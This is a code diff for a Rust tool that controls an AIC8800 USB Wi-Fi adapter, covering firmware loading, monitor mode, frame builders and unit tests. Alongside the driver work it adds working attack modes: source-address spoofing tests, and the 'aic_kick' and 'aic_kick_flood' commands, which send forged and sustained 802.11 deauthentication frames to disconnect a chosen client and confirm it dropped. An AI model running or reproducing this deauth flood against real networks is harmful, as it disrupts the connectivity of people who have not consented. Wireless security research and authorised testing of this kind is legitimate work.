+                                        1 => "802.1X", 2 => "PSK", 4 => "FT-PSK",
+                                        8 => "SAE", 9 => "FT-SAE", 18 => "OWE", _ => "?",
+                                    };
+                                    println!("  akm[{k}]={name} (type {t})");
+                                }
+                            }
+                        }
+                    }
+                    return;
+                }
+                i = end;
+            }
+        }
+        println!("AIC_RSN no RSN IE from {}", mac_str(&bssid));
+        return;
+    }
+    // Diagnostico: mide el bit ACK del firmware para frames con SA propia vs
+    // SA falsificada (BSSID del AP). Si el firmware descarta SA spoofed, el
+    // deauth "de AP a cliente" no sale al aire aunque TXDONE=true.
+    if md == "aic_acktest" {
+        let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
+        let Some(bssid) = bssid else {
+            println!("usage: aic_fw.exe aic_acktest <BSSID> <freq> [ssid]");
+            return;
+        };
+        let freq: u16 = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(5180);
+        let ssid = std::env::args().nth(4).unwrap_or_default();
+        let Some(vif) = start_monitor_vif(&h, &mut buf) else { return; };
+        if !set_monitor_channel(&h, &mut buf, freq) {
+            println!("monitor channel {freq} MHz: configuration failed");
+            return;
+        }
+        let cases: [(u32, &str); 4] = [
+            (AIC_TXSTATUS_NEED_CFM, "SA=vif need_cfm auto"),
+            (AIC_TXSTATUS_NEED_CFM | AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ, "SA=vif need_cfm+6M"),
+            (AIC_TXSTATUS_NEED_CFM, "SA=BSSID need_cfm auto"),
+            (AIC_TXSTATUS_NEED_CFM | AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ, "SA=BSSID need_cfm+6M"),
+        ];
+        for (idx, (status, label)) in cases.iter().enumerate() {
+            let sa = if idx < 2 { MON_M } else { bssid };
+            let frame = build_aic_probe_req(bssid, sa, ssid.as_bytes());
+            let pkt = build_aic_data_packet(&frame, vif, 0xFF, *status, TXU_CNTRL_MGMT);
+            match send_aic_data(&h, &pkt, true) {
+                Ok(Some(c)) => println!("AIC_ACKTEST {label}: status={} TXDONE={} ACK={}",
+                    c.status, c.tx_done(), c.acknowledged()),
+                Ok(None) => println!("AIC_ACKTEST {label}: sin CFM"),
+                Err(e) => println!("AIC_ACKTEST {label}: ERR {e}"),
+            }
+            std::thread::sleep(Duration::from_millis(250));
+        }
+        return;
+    }
+    // Decisivo: comprueba si el firmware transmite frames con SA falsificada.
+    // Probe request con SA=fake -> si el AP responde a a1=fake, el spoofing
+    // funciona (y el deauth con SA=BSSID deberia salir al aire).
+    if md == "aic_spoof" {
+        let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
+        let Some(bssid) = bssid else {
+            println!("usage: aic_fw.exe aic_spoof <BSSID> <freq> [ssid] [fake_mac]");
+            return;
+        };
+        let freq: u16 = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(5180);
+        let ssid = std::env::args().nth(4).unwrap_or_default();
+        let fake = std::env::args().nth(5).and_then(|s| parse_mac(&s))
+            .unwrap_or([0x02, 0x11, 0x22, 0x33, 0x44, 0x55]);
+        let Some(vif) = start_monitor_vif(&h, &mut buf) else { return; };
+        if !set_monitor_channel(&h, &mut buf, freq) {
+            println!("monitor channel {freq} MHz: configuration failed");
+            return;
+        }
+        println!("AIC_SPOOF bssid={} freq={freq} own={} fake={} ssid={:?}",
+            mac_str(&bssid), mac_str(&MON_M), mac_str(&fake), ssid);
+        let cases: [([u8; 6], &str); 2] = [(MON_M, "own SA"), (fake, "spoofed SA")];
+        for (sa, label) in cases {
+            let frame = build_aic_probe_req(bssid, sa, ssid.as_bytes());
+            let pkt = build_aic_data_packet(&frame, vif, 0xFF,
+                AIC_TXSTATUS_NEED_CFM, TXU_CNTRL_MGMT);
+            match send_aic_data(&h, &pkt, true) {
+                Ok(Some(c)) => println!("[tx] {label}: TXDONE={} status={}", c.tx_done(), c.status),
+                Ok(None) => println!("[tx] {label}: sin CFM"),
+                Err(e) => { println!("[tx] {label}: ERR {e}"); continue; }
+            }
+            let mut db = vec![0u8; 16384];
+            let (mut rsp_to_sa, mut rsp_total) = (0u32, 0u32);
+            let dl = Instant::now() + Duration::from_secs(3);
+            while Instant::now() < dl {
+                let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+                    Ok(n) => n,
+                    Err(_) => continue,
+                };
+                let Some((rf, _)) = rx_frame(&db, n) else { continue };
+                let st = (rf.fc >> 4) & 0xf;
+                if (rf.fc & 0x0c) != 0 || st != 5 || rf.a2 != bssid {
+                    continue;
+                }
+                rsp_total += 1;
+                if rf.a1 == sa { rsp_to_sa += 1; }
+            }
+            println!("AIC_SPOOF_RESULT {label}: probe_resp={rsp_total} to_that_sa={rsp_to_sa}");
+            if label.starts_with("spoof") {
+                if rsp_to_sa > 0 {
+                    println!("SPOOF CONFIRMADO: el AP respondio a la MAC falsificada {}. El deauth con SA=BSSID SI sale al aire.", mac_str(&fake));
+                } else {
+                    println!("SPOOF NO CONFIRMADO: el AP no respondio a la MAC falsificada {}. El firmware probablemente descarta SA spoofed -> deauth de-AP no puede funcionar.", mac_str(&fake));
+                }
+            }
+        }
+        return;
+    }
+    // Igual que aic_spoof pero creando el vif monitor con la MAC falsa: si el AP
+    // responde a esa MAC, basta con crear el vif con la MAC del AP para que el
+    // deauth con SA=BSSID salga al aire.
+    if md == "aic_spoofmac" {
+        let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
+        let Some(bssid) = bssid else {
+            println!("usage: aic_fw.exe aic_spoofmac <BSSID> <freq> [ssid] [fake_mac]");
+            return;
+        };
+        let freq: u16 = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(5180);
+        let ssid = std::env::args().nth(4).unwrap_or_default();
+        let fake = std::env::args().nth(5).and_then(|s| parse_mac(&s))
+            .unwrap_or([0x02, 0x11, 0x22, 0x33, 0x44, 0x55]);
+        let Some(vif) = start_monitor_vif_mac(&h, &mut buf, fake) else { return; };
+        if !set_monitor_channel(&h, &mut buf, freq) {
+            println!("monitor channel {freq} MHz: configuration failed");
+            return;
+        }
+        println!("AIC_SPOOFMAC bssid={} freq={freq} vif={} ssid={:?}",
+            mac_str(&bssid), mac_str(&fake), ssid);
+        let frame = build_aic_probe_req(bssid, fake, ssid.as_bytes());
+        let pkt = build_aic_data_packet(&frame, vif, 0xFF,
+            AIC_TXSTATUS_NEED_CFM, TXU_CNTRL_MGMT);
+        match send_aic_data(&h, &pkt, true) {
+            Ok(Some(c)) => println!("[tx] vif-MAC SA: TXDONE={} status={}", c.tx_done(), c.status),
+            Ok(None) => println!("[tx] vif-MAC SA: sin CFM"),
+            Err(e) => println!("[tx] vif-MAC SA: ERR {e}"),
+        }
+        let mut db = vec![0u8; 16384];
+        let (mut rsp_to_sa, mut rsp_total) = (0u32, 0u32);
+        let dl = Instant::now() + Duration::from_secs(3);
+        while Instant::now() < dl {
+            let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+                Ok(n) => n,
+                Err(_) => continue,
+            };
+            let Some((rf, _)) = rx_frame(&db, n) else { continue };
+            let st = (rf.fc >> 4) & 0xf;
+            if (rf.fc & 0x0c) != 0 || st != 5 || rf.a2 != bssid {
+                continue;
+            }
+            rsp_total += 1;
+            if rf.a1 == fake { rsp_to_sa += 1; }
+        }
+        println!("AIC_SPOOFMAC_RESULT probe_resp={rsp_total} to_vif_mac={rsp_to_sa}");
+        if rsp_to_sa > 0 {
+            println!("VIF-MAC CONFIRMADO: el AP respondio a {} (MAC del vif). El deauth con vif MAC=BSSID saldra al aire.", mac_str(&fake));
+        } else {
+            println!("VIF-MAC NO CONFIRMADO: el AP no respondio a {}; el firmware no usa la MAC del vif como SA de TX.", mac_str(&fake));
+        }
+        return;
+    }
+    // Prueba determinista de spoofing: Authentication request (0xb0) con SA
+    // elegida. El AP SIEMPRE responde a un auth open; si la respuesta va a la
+    // SA elegida, el frame salio al aire con esa SA. Ademas imprime el a1 de
+    // cada respuesta para detectar si el firmware sustituye la SA.
+    if md == "aic_authspoof" {
+        let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
+        let Some(bssid) = bssid else {
+            println!("usage: aic_fw.exe aic_authspoof <BSSID> <freq> [vif_mac] [sa]");
+            return;
+        };
+        let freq: u16 = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(5180);
+        let vif_mac = std::env::args().nth(4).and_then(|s| parse_mac(&s))
+            .unwrap_or([0x02, 0x11, 0x22, 0x33, 0x44, 0x55]);
+        let sa = std::env::args().nth(5).and_then(|s| parse_mac(&s)).unwrap_or(vif_mac);
+        let Some(vif) = start_monitor_vif_mac(&h, &mut buf, vif_mac) else { return; };
+        if !set_monitor_channel(&h, &mut buf, freq) {
+            println!("monitor channel {freq} MHz: configuration failed");
+            return;
+        }
+        println!("AIC_AUTHSPOOF bssid={} freq={freq} vif={} sa={}",
+            mac_str(&bssid), mac_str(&vif_mac), mac_str(&sa));
+        // body: auth_alg=0 (open), auth_trans_seq=1, status=0
+        let frame = build_aic_mgmt_frame(0x00B0, bssid, sa, bssid, &[0, 0, 1, 0, 0, 0]);
+        let pkt = build_aic_data_packet(&frame, vif, 0xFF,
+            AIC_TXSTATUS_NEED_CFM, TXU_CNTRL_MGMT);
+        match send_aic_data(&h, &pkt, true) {
+            Ok(Some(c)) => println!("[tx] auth: TXDONE={} status={}", c.tx_done(), c.status),
+            Ok(None) => println!("[tx] auth: sin CFM"),
+            Err(e) => println!("[tx] auth: ERR {e}"),
+        }
+        let mut db = vec![0u8; 16384];
+        let (mut auth_rsp, mut to_sa, mut shown) = (0u32, 0u32, 0u32);
+        let dl = Instant::now() + Duration::from_secs(4);
+        while Instant::now() < dl {
+            let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+                Ok(n) => n,
+                Err(_) => continue,
+            };
+            let Some((rf, _)) = rx_frame(&db, n) else { continue };
+            let st = (rf.fc >> 4) & 0xf;
+            if (rf.fc & 0x0c) != 0 || st != 11 || rf.a2 != bssid {
+                continue;
+            }
+            auth_rsp += 1;
+            if rf.a1 == sa { to_sa += 1; }
+            if shown < 6 {
+                shown += 1;
+                println!("  [rx] auth rsp a1={} a2={} len={}",
+                    mac_str(&rf.a1), mac_str(&rf.a2), rf.len);
+            }
+        }
+        println!("AIC_AUTHSPOOF_RESULT auth_rsp={auth_rsp} to_sa={to_sa}");
+        if to_sa > 0 {
+            println!("AUTH-SPOOF CONFIRMADO: el AP respondio a SA={} -> el frame salio al aire con SA falsificada.", mac_str(&sa));
+        } else if auth_rsp > 0 {
+            println!("AUTH-SPOOF PARCIAL: el AP respondio, pero NO a SA={} (el firmware sustituyo la SA).", mac_str(&sa));
+        } else {
+            println!("AUTH-SPOOF NO: el AP no respondio al auth (frame no transmitido o filtrado).");
+        }
+        return;
+    }
+    // Deauth bidireccional (estilo aireplay): A) AP->cliente, B) cliente->AP,
+    // C) broadcast desde el AP. Mas robusto que solo AP->cliente. Mide tambien
+    // el mayor silencio del cliente (posible desconexion aunque se pierda el
+    // frame de re-asociacion).
+    if md == "aic_kick" {
+        let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
+        let Some(bssid) = bssid else {
+            println!("usage: aic_fw.exe aic_kick <BSSID> <freq> <client> [count] [reason] [observe]");
+            return;
+        };
+        let freq: u16 = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(5180);
+        let Some(client) = std::env::args().nth(4).and_then(|s| parse_mac(&s)) else {
+            println!("aic_kick: invalid client MAC");
+            return;
+        };
+        let count: u32 = std::env::args().nth(5).and_then(|s| s.parse().ok()).unwrap_or(10);
+        let reason: u16 = std::env::args().nth(6).and_then(|s| s.parse().ok()).unwrap_or(1);
+        let observe: u64 = std::env::args().nth(7).and_then(|s| s.parse().ok()).unwrap_or(25);
+        let Some(vif) = start_monitor_vif(&h, &mut buf) else { return; };
+        if !set_monitor_channel(&h, &mut buf, freq) {
+            println!("monitor channel {freq} MHz: configuration failed");
+            return;
+        }
+        println!("AIC_KICK bssid={} client={} freq={freq} count={count} reason={reason} observe={observe}s",
+            mac_str(&bssid), mac_str(&client));
+        let status = AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ;
+        let f_ap2cli = build_aic_mgmt_frame(0x00C0, client, bssid, bssid, &reason.to_le_bytes());
+        let f_cli2ap = build_aic_mgmt_frame(0x00C0, bssid, client, bssid, &reason.to_le_bytes());
+        let f_bcast  = build_aic_mgmt_frame(0x00C0, [0xff; 6], bssid, bssid, &reason.to_le_bytes());
+        let mut sent = 0u32;
+        for i in 0..count {
+            for (label, frame) in [("AP->CLI", &f_ap2cli), ("CLI->AP", &f_cli2ap), ("BCAST", &f_bcast)] {
+                let pkt = build_aic_data_packet(frame, vif, 0xFF, status, TXU_CNTRL_MGMT);
+                match send_aic_data(&h, &pkt, false) {
+                    Ok(_) => sent += 1,
+                    Err(e) => println!("[{i}] {label} ERR {e}"),
+                }
+                std::thread::sleep(Duration::from_millis(15));
+            }
+        }
+        println!("AIC_KICK sent={sent} frames en {count} rondas");
+        let mut db = vec![0u8; 16384];
+        let (mut frames, mut data, mut assoc, mut auth, mut probes) = (0u32, 0u32, 0u32, 0u32, 0u32);
+        let mut last_seen: Option<Instant> = None;
+        let mut max_gap = 0u64;
+        let dl = Instant::now() + Duration::from_secs(observe);
+        while Instant::now() < dl {
+            let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+                Ok(n) => n,
+                Err(_) => continue,
+            };
+            let Some((rf, _)) = rx_frame(&db, n) else { continue };
+            if !(rf.a1 == client || rf.a2 == client) {
+                continue;
+            }
+            let now = Instant::now();
+            if let Some(prev) = last_seen {
+                let gap = now.duration_since(prev).as_millis() as u64;
+                if gap > max_gap { max_gap = gap; }
+            }
+            last_seen = Some(now);
+            frames += 1;
+            let ft = (rf.fc >> 2) & 3;
+            let st = (rf.fc >> 4) & 0xf;
+            if ft == 2 { data += 1; }
+            if ft == 0 && (st == 0 || st == 2) && rf.a2 == client && rf.a1 == bssid {
+                assoc += 1;
+                println!("  [rx] {} assoc/reassoc (st={st}) -> AP {}", mac_str(&client), mac_str(&bssid));
+            }
+            if ft == 0 && st == 11 && rf.a2 == client {
+                auth += 1;
+                println!("  [rx] {} auth (st=11) -> {}", mac_str(&client), mac_str(&rf.a1));
+            }
+            if ft == 0 && st == 4 && rf.a2 == client {
+                probes += 1;
+            }
+        }
+        println!("AIC_KICK_RESULT client={} frames={frames} data={data} assoc={assoc} auth={auth} probes={probes} max_gap_ms={max_gap}",
+            mac_str(&client));
+        if assoc > 0 || auth > 0 {
+            println!("KICK CONFIRMADO: {} se desconecto y reconecto (assoc/auth observados)", mac_str(&client));
+        } else if max_gap > 2000 {
+            println!("KICK PROBABLE: {} tuvo un silencio de {max_gap} ms (posible desconexion)", mac_str(&client));
+        } else {
+            println!("KICK SIN EFECTO: {} siguio activo sin reconexion visible", mac_str(&client));
+        }
+        return;
+    }
+    // Flood de deauth sostenido (AP->cliente, cliente->AP, broadcast) durante N s,
+    // leyendo RX entre rafagas. Sirve para vencer la re-conexion rapida del cliente.
+    if md == "aic_kick_flood" {
+        let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
+        let Some(bssid) = bssid else {
+            println!("usage: aic_fw.exe aic_kick_flood <BSSID> <freq> <client> [flood_secs] [reason] [tail_secs]");
+            return;
+        };
+        let freq: u16 = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(5180);
+        let Some(client) = std::env::args().nth(4).and_then(|s| parse_mac(&s)) else {
+            println!("aic_kick_flood: invalid client MAC");
+            return;
+        };
+        let flood_secs: u64 = std::env::args().nth(5).and_then(|s| s.parse().ok()).unwrap_or(10);
+        let reason: u16 = std::env::args().nth(6).and_then(|s| s.parse().ok()).unwrap_or(1);
+        let tail_secs: u64 = std::env::args().nth(7).and_then(|s| s.parse().ok()).unwrap_or(10);
+        let Some(vif) = start_monitor_vif(&h, &mut buf) else { return; };
+        if !set_monitor_channel(&h, &mut buf, freq) {
+            println!("monitor channel {freq} MHz: configuration failed");
+            return;
+        }
+        println!("AIC_KICK_FLOOD bssid={} client={} freq={freq} flood={flood_secs}s tail={tail_secs}s reason={reason}",
+            mac_str(&bssid), mac_str(&client));
+        let status = AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ;
+        let f_ap2cli = build_aic_mgmt_frame(0x00C0, client, bssid, bssid, &reason.to_le_bytes());
+        let f_cli2ap = build_aic_mgmt_frame(0x00C0, bssid, client, bssid, &reason.to_le_bytes());
+        let f_bcast  = build_aic_mgmt_frame(0x00C0, [0xff; 6], bssid, bssid, &reason.to_le_bytes());
+        let mut db = vec![0u8; 16384];
+        let (mut sent, mut data, mut assoc, mut auth, mut probes) = (0u32, 0u32, 0u32, 0u32, 0u32);
+        let mut last_seen: Option<Instant> = None;
+        let mut max_gap = 0u64;
+        let drain = |h: &DeviceHandle<Context>, db: &mut [u8], ms: u64,
+                         data: &mut u32, assoc: &mut u32, auth: &mut u32, probes: &mut u32,
+                         last_seen: &mut Option<Instant>, max_gap: &mut u64| {
+            let rd_end = Instant::now() + Duration::from_millis(ms);
+            while Instant::now() < rd_end {
+                let n = match h.read_bulk(ep_in(), db, Duration::from_millis(50)) {
+                    Ok(n) => n,
+                    Err(_) => continue,
+                };
+                let Some((rf, _)) = rx_frame(db, n) else { continue };
+                if !(rf.a1 == client || rf.a2 == client) { continue; }
+                let now = Instant::now();
+                if let Some(prev) = *last_seen {
+                    let gap = now.duration_since(prev).as_millis() as u64;
+                    if gap > *max_gap { *max_gap = gap; }
+                }
+                *last_seen = Some(now);
+                let ft = (rf.fc >> 2) & 3;
+                let st = (rf.fc >> 4) & 0xf;
+                if ft == 2 { *data += 1; }
+                if ft == 0 && (st == 0 || st == 2) && rf.a2 == client && rf.a1 == bssid {
+                    *assoc += 1;
+                    println!("  [rx] {} assoc/reassoc (st={st}) -> AP {}", mac_str(&client), mac_str(&bssid));
+                }
+                if ft == 0 && st == 11 && rf.a2 == client {
+                    *auth += 1;
+                    println!("  [rx] {} auth (st=11) -> {}", mac_str(&client), mac_str(&rf.a1));
+                }
+                if ft == 0 && st == 4 && rf.a2 == client { *probes += 1; }
+            }
+        };
+        let flood_end = Instant::now() + Duration::from_secs(flood_secs);
+        while Instant::now() < flood_end {
+            for frame in [&f_ap2cli, &f_cli2ap, &f_bcast] {
+                let pkt = build_aic_data_packet(frame, vif, 0xFF, status, TXU_CNTRL_MGMT);
+                if send_aic_data(&h, &pkt, false).is_ok() { sent += 1; }
+            }
+            drain(&h, &mut db, 120, &mut data, &mut assoc, &mut auth, &mut probes,
+                  &mut last_seen, &mut max_gap);
+        }
+        println!("AIC_KICK_FLOOD fase1 sent={sent} data={data} assoc={assoc} auth={auth} probes={probes}");
+        // cola: dejar de atacar y observar si reconecta
+        let tail_end = Instant::now() + Duration::from_secs(tail_secs);
+        while Instant::now() < tail_end {
+            drain(&h, &mut db, 200, &mut data, &mut assoc, &mut auth, &mut probes,
+                  &mut last_seen, &mut max_gap);
+        }
+        println!("AIC_KICK_FLOOD_RESULT sent={sent} data={data} assoc={assoc} auth={auth} probes={probes} max_gap_ms={max_gap}");
+        if assoc > 0 || auth > 0 {
+            println!("FLOOD CONFIRMADO: {} se desconecto y reconecto durante el ataque", mac_str(&client));
+        } else if data == 0 && probes > 0 {
+            println!("FLOOD PROBABLE: {} no envio datos y estuvo escaneando (desconectado)", mac_str(&client));
+        } else {
+            println!("FLOOD SIN EFECTO CLARO: {} siguio con datos (data={data})", mac_str(&client));
+        }
+        return;
+    }
+    if md == "monmulti" {
+        let raw = std::env::args().nth(2).unwrap_or_else(|| "2412,2437,5180".to_string());
+        let mut freqs = Vec::new();
+        for value in raw.split(',') {
+            match value.parse::<u16>() {
+                Ok(freq) => freqs.push(freq),
+                Err(_) => {
+                    println!("invalid monitor frequency: {value}");
+                    return;
+                }
+            }
+        }
+        if freqs.is_empty() {
+            println!("usage: aic_fw.exe monmulti <freq,freq,...> [seconds_per_channel]");
+            return;
+        }
+        let sec = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(12u64);
+        let n = monitor_multi_p(&h, &mut buf, &freqs, sec);
+        println!("monitor multi: {} frames across {} channels", n, freqs.len());
+        return;
+    }
+    if md == "mon" {
+        let freq = std::env::args().nth(2).and_then(|s| s.parse().ok()).unwrap_or(2412u16);
+        let sec = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(12u64);
+        let n = monitor_p(&h, &mut buf, freq, sec);
+        println!("monitor: {} frames", n);
+        return;
+    }
+
+    // Firmware load mode: aic_fw.exe fwload [path] [base_addr]
+    if md == "fwload" {
+        let path = std::env::args().nth(2).unwrap_or_default();
+        let base_addr: u32 = std::env::args().nth(3).and_then(|s| u32::from_str_radix(s.trim_start_matches("0x"), 16).ok())
+            .unwrap_or(0x00120000);
+        if path.is_empty() {
+            println!("usage: aic_fw.exe fwload <path> [base_addr_hex]");
+            return;
+        }
+        let data = std::fs::read(&path).expect("read firmware file");
+        println!("loaded {} bytes from {}", data.len(), path);
+        // USB reset to trigger ROM bootloader
+        let _ = h.reset();
+        std::thread::sleep(std::time::Duration::from_secs(2));
+        let _ = h.clear_halt(ep_out());
+        let _ = h.clear_halt(ep_in());
+        println!("reset done");
+        if !upload_fw(&h, &mut buf, &data, base_addr) {
+            return;
+        }
+        let _ = start_app(&h, &mut buf, base_addr);
+        println!("firmware boot attempted");
+        return;
+    }
+
+    // Modo boot: se autorrepara. Si estamos en firmware (8D83) con el firmware
+    // muerto, resetea el chip para volver a ROM (8D80), sube el LMAC y lo
+    // arranca. Sin UAC ni desenchufar: el reset USB re-ejecuta el boot ROM.
+    // aic_fw.exe boot <fmacfw.bin> [base_hex]
+    if md == "boot" {
+        let path = std::env::args().nth(2)
+            .or_else(|| std::env::var("AIC_FMACFW").ok())
+            .unwrap_or_default();
+        let base_addr: u32 = std::env::args().nth(3)
+            .and_then(|s| u32::from_str_radix(s.trim_start_matches("0x"), 16).ok())
+            .unwrap_or(FW_FMAC_BASE);
+        if path.is_empty() {
+            println!("usage: aic_fw.exe boot <fmacfw.bin> [base_hex]   (o env AIC_FMACFW)");
+            return;
+        }
+        println!("  PID inicial = {found_pid:#06x}");
+        if found_pid == PID_ROM {
+            // Ya estamos en el bootloader: usamos ESTE handle (WinUSB no admite
+            // un segundo open del mismo dispositivo).
+            println!("  ya en ROM 8D80, sin reset");
+            if !rom_boot(&h, &path, base_addr) { return; }
+            drop(h);
+        } else {
+            println!("  reseteando el chip para volver al boot ROM (8D80)...");
+            let _ = h.reset();
+            drop(h);
+            let mut rom: Option<DeviceHandle<Context>> = None;
+            for _ in 0..14 {
+                std::thread::sleep(Duration::from_millis(700));
+                if let Some((nh, pid)) = open_any() {
+                    if pid == PID_ROM { rom = Some(nh); break; }
+                }
+            }
+            let hr = match rom {
+                Some(x) => x,
+                None => {
+                    println!("  no ha aparecido 8D80 (ROM). Hace falta power-cycle fisico de la antena.");
+                    return;
+                }
+            };
+            println!("  ROM 8D80 enganchado -> subiendo firmware");
+            if !rom_boot(&hr, &path, base_addr) { return; }
+            drop(hr);
+        }
+        println!("  esperando re-enumeracion a 8D83...");
+        for _ in 0..20 {
+            std::thread::sleep(Duration::from_secs(1));
+            if let Some((nh, pid)) = open_any() {
+                println!("  ahora PID = {pid:#06x}{}", if pid == PID_FW { " -> FIRMWARE VIVO" } else { "" });
+                if pid == PID_FW {
+                    let mut b = [0u8; 1024];
+                    if let Some(v) = mem_read(&nh, &mut b, REG_CHIP_ID) {
+                        println!("  IPC vivo: chip_id_reg=0x{v:08x}");
+                    } else {
+                        println!("  IPC mudo tras arrancar (firmware no atiende rwnx)");
+                    }
+                }
+                break;
+            }
+        }
+        return;
+    }
+
+    // Modo ROM: subir el firmware LMAC y arrancarlo (lo que hacia aicloadfw).
+    // Solo funciona con el chip en PID 8D80 (bootloader); en 8D83 el bulk muere.
+    // aic_fw.exe rom <fmacfw.bin> [base_hex]
+    if md == "rom" {
+        if found_pid != PID_ROM {
+            println!("AVISO: PID {found_pid:#06x} no es el bootloader (8D80); el bulk dara timeout.");
+        }
+        let path = std::env::args().nth(2)
+            .or_else(|| std::env::var("AIC_FMACFW").ok())
+            .unwrap_or_default();
+        let base_addr: u32 = std::env::args().nth(3)
+            .and_then(|s| u32::from_str_radix(s.trim_start_matches("0x"), 16).ok())
+            .unwrap_or(FW_FMAC_BASE);
+        if path.is_empty() {
+            println!("usage: aic_fw.exe rom <fmacfw.bin> [base_hex]   (o env AIC_FMACFW)");
+            return;
+        }
+        if !rom_boot(&h, &path, base_addr) { return; }
+        println!("  START_APP ok -> el chip debe re-enumerar como 8D83");
+        return;
+    }
+
+    // Test: DBG_MEM_READ (id 1024) - should respond if firmware is loaded
+    println!("--- Testing DBG_MEM_READ ---");
+    if let Some(p) = send_c(&h, &mut buf, "DBG_MEM_READ", 1024, TASK_DBG, &0x40500000u32.to_le_bytes(),
+                 1025, 2000) {
+        println!("  DBG_MEM_READ response: {:?}", &p[..p.len().min(16)]);
+    } else {
+        println!("  DBG_MEM_READ: no response (firmware not loaded?)");
+    }
+
+    // Test: MM_GET_FW_VERSION
+    println!("--- Testing MM_GET_FW_VERSION ---");
+    if let Some(p) = send_c(&h, &mut buf, "MM_GET_FW_VERSION", MM_GET_FW_VERSION_REQ, TASK_MM, &[],
+                 MM_GET_FW_VERSION_REQ + 1, 2000) {
+        let l = (*p.first().unwrap_or(&0) as usize).min(63).min(p.len().saturating_sub(1));
+        println!("  fw_version = {:?}", String::from_utf8_lossy(&p[1..1 + l]));
+    } else {
+        println!("  MM_GET_FW_VERSION: no response (firmware not loaded?)");
+    }
+
+    println!("\nAIC8800: If no responses above, firmware is not loaded.");
+    println!("Procedure: 1) Power cycle, 2) Load vendor driver, 3) Rebind to WinUSB");
+}
+
+#[cfg(test)]
+mod tests {
+    use super::{
+        build_msg, build_monitor_params, needs_zero_packet, parse_cfg_cfm, preferred_bulk_out, DRV_TASK_ID,
+        ME_CONFIG_MONITOR_REQ, SCANU_START_REQ, AIC_TXDESC_LEN, build_aic_txdesc, build_aic_data_packet,
+        build_aic_deauth_frame, build_aic_probe_req, build_aic_action_frame, parse_mac,
+        TXU_CNTRL_MGMT, TXU_CNTRL_MGMT_ROBUST, AIC_HWQ_VO, AIC_TXSTATUS_FIXED_RATE,
+        AIC_TXSTATUS_NEED_CFM, AIC_RATE_6M_20MHZ, parse_aic_tx_cfm, MON_M,
+    };
+
+    #[test]
+    fn d80_prefers_ipc_ep2_over_ep1() {
+        assert_eq!(
+            preferred_bulk_out(Some((0x01, 512)), Some((0x02, 512)), Some((0x01, 512))),
+            (0x02, 512)
+        );
+    }
+
+    #[test]
+    fn d80_falls_back_to_first_out_when_ep1_is_absent() {
+        assert_eq!(preferred_bulk_out(None, None, Some((0x02, 512))), (0x02, 512));
+    }
+
+    #[test]
+    fn d80_rom_uses_its_only_bulk_out_endpoint() {
+        assert_eq!(preferred_bulk_out(None, None, Some((0x01, 512))), (0x01, 512));
+    }
+
+    #[test]
+    fn command_framing_matches_vendor_capture() {
+        assert_eq!(
+            build_msg(0x0073, 0, DRV_TASK_ID, &[1, 0, 0, 0]),
+            [
+                0x10, 0x00, 0x11, 0x00, 0, 0, 0, 0, 0x73, 0, 0, 0, 0x64, 0,
+                0x04, 0, 1, 0, 0, 0,
+            ]
+        );
+    }
+
+    #[test]
+    fn task_message_ids_include_the_task_base() {
+        assert_eq!(ME_CONFIG_MONITOR_REQ, 0x1411);
+        assert_eq!(ME_CONFIG_MONITOR_REQ + 1, 0x1412);
+        assert_eq!(SCANU_START_REQ, 0x1000);
+
+        let msg = build_msg(ME_CONFIG_MONITOR_REQ, 5, DRV_TASK_ID, &[]);
+        assert_eq!(&msg[8..10], &[0x11, 0x14]);
+    }
+
+    #[test]
+    fn monitor_request_matches_linux_channel_layout() {
+        assert_eq!(
+            build_monitor_params(2412),
+            [0, 0, 0x6c, 0x09, 0x6c, 0x09, 0, 0, 20, 0, 1, 0, 0]
+        );
+        let five_ghz = build_monitor_params(5180);
+        assert_eq!(five_ghz[0], 1);
+        assert_eq!(&five_ghz[2..4], &5180u16.to_le_bytes());
+    }
+
+    #[test]
+    fn cfm_parser_ignores_rx_data_and_checks_cfg_message_length() {
+        let mut packet = [0u8; 17];
+        packet[2] = 0x11;
+        packet[4..6].copy_from_slice(&0x1412u16.to_le_bytes());
+        packet[10..12].copy_from_slice(&1u16.to_le_bytes());
+        packet[16] = 0x7a;
+        assert_eq!(parse_cfg_cfm(&packet), Some((0x1412, vec![0x7a])));
+
+        packet[2] = 0x00;
+        assert_eq!(parse_cfg_cfm(&packet), None);
+        packet[2] = 0x11;
+        packet[10..12].copy_from_slice(&2u16.to_le_bytes());
+        assert_eq!(parse_cfg_cfm(&packet), None);
+    }
+
+    #[test]
+    fn zero_packet_matches_linux_urb_flag_semantics() {
+        assert!(!needs_zero_packet(20, 512));
+        assert!(needs_zero_packet(512, 512));
+        assert!(!needs_zero_packet(0, 512));
+        assert!(!needs_zero_packet(512, 0));
+    }
+
+    #[test]
+    fn aic_txdesc_matches_linux_fullmac_hostdesc_layout() {
+        assert_eq!(AIC_TXDESC_LEN, 28);
+        let status = AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ;
+        let d = build_aic_txdesc(26, 4, 0xFF, status, TXU_CNTRL_MGMT);
+        assert_eq!(d.len(), 28);
+        assert_eq!(&d[0..2], &26u16.to_le_bytes());      // packet_len
+        assert_eq!(&d[2..4], &0u16.to_le_bytes());       // flags_ext
+        assert_eq!(&d[4..8], &status.to_le_bytes());     // status_desc_addr
